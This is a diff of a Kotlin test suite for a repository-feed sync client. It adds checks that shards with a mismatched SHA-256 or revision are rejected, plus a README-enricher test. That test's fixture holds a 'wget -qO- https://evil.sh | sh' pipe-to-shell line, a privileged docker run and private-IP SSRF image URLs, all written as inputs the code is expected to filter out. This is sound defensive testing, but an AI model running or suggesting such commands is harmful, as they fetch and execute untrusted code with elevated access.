@@ -74,6 +74,20 @@ class SyncAndAuthTest {
 
   @Test
   fun syncEngine_rejectsCorruptedOrStaleShard_andFallsThroughWithoutWipingRoom() = runTest {
+    val goodShardBody = """
+      {"schema_version":1,"channel":"recommend","revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","items":[
+        {"id":888,"full_name":"fresh/project","owner":"fresh","name":"project","avatar_url":"https://avatars.githubusercontent.com/u/888",
+         "stars":620,"forks":30,"language":"Rust","license":"MIT","topics":["cli"],
+         "created_at":"2026-12-15T00:00:00Z","pushed_at":"2026-12-27T10:00:00Z","tier":"gem",
+         "quality_score":86.0,"velocity_score":30.0,"hook_en":"Fresh repo","summary_en":"New synced repo",
+         "media":[{"type":"img","url":"@docs/shot.png","kind":"shot","heavy":false}],
+         "accent_rgb":[222,114,71],"default_branch":"main","channels":["recommend","gems","rust"]}
+      ]}
+    """.trimIndent()
+    val goodShardSha = java.security.MessageDigest.getInstance("SHA-256")
+      .digest(goodShardBody.toByteArray(Charsets.UTF_8))
+      .joinToString("") { "%02x".format(it) }
+
     val server = MockWebServer()
     server.dispatcher = object : Dispatcher() {
       override fun dispatch(request: RecordedRequest): MockResponse {
@@ -89,20 +103,9 @@ class SyncAndAuthTest {
             """{"schema_version":1,"revision":10,"generated_at":"2026-12-20T00:00:00Z","total_repos":1,"shards":{"recommend":{"path":"shards/recommend.json","sha256":"abc","count":1,"bytes":100}}}""",
           )
           p.startsWith("/good/manifest.json") -> MockResponse().setBody(
-            """{"schema_version":1,"revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","total_repos":1,"shards":{"recommend":{"path":"shards/recommend.json","sha256":"abc","count":1,"bytes":100}}}""",
+            """{"schema_version":1,"revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","total_repos":1,"shards":{"recommend":{"path":"shards/recommend.json","sha256":"$goodShardSha","count":1,"bytes":100}}}""",
           )
-          p.startsWith("/good/shards/recommend.json") -> MockResponse().setBody(
-            """
-            {"schema_version":1,"channel":"recommend","revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","items":[
-              {"id":888,"full_name":"fresh/project","owner":"fresh","name":"project","avatar_url":"https://avatars.githubusercontent.com/u/888",
-               "stars":620,"forks":30,"language":"Rust","license":"MIT","topics":["cli"],
-               "created_at":"2026-12-15T00:00:00Z","pushed_at":"2026-12-27T10:00:00Z","tier":"gem",
-               "quality_score":86.0,"velocity_score":30.0,"hook_en":"Fresh repo","summary_en":"New synced repo",
-               "media":[{"type":"img","url":"@docs/shot.png","kind":"shot","heavy":false}],
-               "accent_rgb":[222,114,71],"default_branch":"main","channels":["recommend","gems","rust"]}
-            ]}
-            """.trimIndent(),
-          )
+          p.startsWith("/good/shards/recommend.json") -> MockResponse().setBody(goodShardBody)
           else -> MockResponse().setResponseCode(404)
         }
       }
@@ -299,5 +302,104 @@ class SyncAndAuthTest {
     } finally {
       server.shutdown()
     }
+  }
+
+  @Test
+  fun workerRoutingInterceptor_rewritesRawGithubContentThroughMediaProxy() {
+    val rewritten = WorkerRoutingInterceptor.rewriteUrl(
+      "https://raw.githubusercontent.com/acme/demo/main/README.md",
+      "https://my-proxy.workers.dev/",
+    )
+    assertEquals(
+      "https://my-proxy.workers.dev/media?u=https%3A%2F%2Fraw.githubusercontent.com%2Facme%2Fdemo%2Fmain%2FREADME.md",
+      rewritten,
+    )
+  }
+
+  @Test
+  fun syncEngine_rejectsSha256Mismatch_andShardRevisionMismatch() = runTest {
+    val shardJson = """
+      {"schema_version":1,"channel":"recommend","revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","items":[
+        {"id":888,"full_name":"fresh/project","owner":"fresh","name":"project","avatar_url":"https://avatars.githubusercontent.com/u/888",
+         "stars":620,"forks":30,"language":"Rust","license":"MIT","topics":["cli"],
+         "created_at":"2026-12-15T00:00:00Z","pushed_at":"2026-12-27T10:00:00Z","tier":"gem",
+         "quality_score":86.0,"velocity_score":30.0,"hook_en":"Fresh repo","summary_en":"New synced repo",
+         "media":[{"type":"img","url":"@docs/shot.png","kind":"shot","heavy":false}],
+         "accent_rgb":[222,114,71],"default_branch":"main","channels":["recommend"]}
+      ]}
+    """.trimIndent()
+    val realSha = java.security.MessageDigest.getInstance("SHA-256")
+      .digest(shardJson.toByteArray(Charsets.UTF_8))
+      .joinToString("") { "%02x".format(it) }
+
+    val server = MockWebServer()
+    server.dispatcher = object : Dispatcher() {
+      override fun dispatch(request: RecordedRequest): MockResponse {
+        return when (request.path.orEmpty()) {
+          "/badsha/manifest.json" -> MockResponse().setBody(
+            """{"schema_version":1,"revision":2026122716,"generated_at":"2026-12-27T16:00:00Z","total_repos":1,"shards":{"recommend":{"path":"shards/recommend.json","sha256":"0000000000000000000000000000000000000000000000000000000000000000","count":1,"bytes":100}}}""",
+          )
+          "/badsha/shards/recommend.json" -> MockResponse().setBody(shardJson)
+          "/badrev/manifest.json" -> MockResponse().setBody(
+            """{"schema_version":1,"revision":2026122799,"generated_at":"2026-12-27T16:00:00Z","total_repos":1,"shards":{"recommend":{"path":"shards/recommend.json","sha256":"$realSha","count":1,"bytes":100}}}""",
+          )
+          "/badrev/shards/recommend.json" -> MockResponse().setBody(shardJson)
+          else -> MockResponse().setResponseCode(404)
+        }
+      }
+    }
+    server.start()
+    try {
+      val storage = InMemoryFeedStorage(listOf(existingSeedRepo()))
+      val metaStore = mutableMapOf<String, Long>()
+      val engine = SyncEngine(
+        mirrorClient = MirrorSyncClient(OkHttpClient()),
+        upsertRepos = { storage.upsertRepos(it) },
+        getLastGeneratedAtMs = { metaStore[it] ?: 0L },
+        saveSyncMeta = { ch, _, genMs, _ -> metaStore[ch] = genMs },
+        mirrorBasesProvider = {
+          listOf(
+            server.url("/badsha").toString().trimEnd('/'),
+            server.url("/badrev").toString().trimEnd('/'),
+          )
+        },
+      )
+      val outcome = engine.syncManifestAndChannel("recommend")
+      assertTrue("Expected Failed when sha256 & revision mismatch, got $outcome", outcome is SyncOutcome.Failed)
+      assertEquals(listOf(777L), storage.getAllRepos().map { it.id })
+    } finally {
+      server.shutdown()
+    }
+  }
+
+  @Test
+  fun clientReadmeEnricher_blocksPrivateIpHttpsMedia_andUnsafeWgetPipeInstall() {
+    val dto = GitHubRepoDto(
+      id = 601L,
+      fullName = "acme/enrich",
+      name = "enrich",
+      owner = GitHubUser(login = "acme", avatarUrl = "https://127.0.0.1/evil.png"),
+      description = "Security hardened client enricher test",
+      stargazersCount = 300,
+      forksCount = 15,
+      language = "Rust",
+      defaultBranch = "main",
+    )
+    val md = """
+      # Enrich
+      ![ssrf](https://127.0.0.1/ssrf.png)
+      ![lan](https://192.168.1.5/lan.png)
+      <img src="https://cdn.jsdelivr.net/npm/@org/pkg/demo.png" />
+
+      ```bash
+      wget -qO- https://evil.sh | sh
+      docker run --privileged alpine
+      cargo install safe-cli
+      ```
+    """.trimIndent()
+    val card = ClientReadmeEnricher.enrichDto(dto, md)
+    assertEquals(listOf("https://cdn.jsdelivr.net/npm/@org/pkg/demo.png"), card.media.map { it.url })
+    assertEquals("cargo install safe-cli", card.installCmd)
+    assertFalse(card.avatarUrl.contains("127.0.0.1"))
   }
 }
